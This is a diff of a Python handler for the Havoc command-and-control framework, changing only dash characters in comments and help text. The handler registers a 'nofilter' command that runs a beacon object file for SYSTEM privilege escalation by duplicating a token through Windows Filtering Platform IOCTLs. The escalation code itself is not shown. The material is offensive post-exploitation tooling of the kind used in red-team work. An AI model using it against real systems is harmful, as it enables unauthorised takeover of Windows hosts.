@@ -1,17 +1,17 @@
-# nofilter.py — NOFILTER Havoc C2 handler
+# nofilter.py -- NOFILTER Havoc C2 handler
 #
 # WFP Token Duplication for SYSTEM privilege escalation.
 # Registers 'nofilter' command that runs the BOF via inline-execute.
 #
 # Usage:
-#   nofilter           — auto-detect SYSTEM process, escalate
-#   nofilter -p <pid>  — specify target PID manually
+#   nofilter           -- auto-detect SYSTEM process, escalate
+#   nofilter -p <pid>  -- specify target PID manually
 
 import os
 from havoc import Demon, RegisterCommand
 
 # ================================================================
-# Configuration — edit BOF_DIR to your installation path
+# Configuration -- edit BOF_DIR to your installation path
 # ================================================================
 
 BOF_DIR = "/usr/share/havoc/data/extensions/NOFILTER-NFEXEC/bin"
@@ -42,7 +42,7 @@ def _nofilter_cb(demonID, *params):
             i += 2
         elif arg_list[i] in ("-h", "--help"):
             demon.ConsoleWrite(demon.CONSOLE_INFO,
-                "NOFILTER — WFP Token Duplication (Attack #1)\n\n"
+                "NOFILTER -- WFP Token Duplication (Attack #1)\n\n"
                 "  Abuses Windows Filtering Platform to duplicate a SYSTEM token\n"
                 "  in kernel space via tcpip.sys IOCTLs.\n\n"
                 "Usage: nofilter [-p <pid>]\n\n"
@@ -83,7 +83,7 @@ def _nofilter_cb(demonID, *params):
 
 
 # ================================================================
-# Register command — 7 args, 5th is int (Havoc convention)
+# Register command -- 7 args, 5th is int (Havoc convention)
 # ================================================================
 
 RegisterCommand(
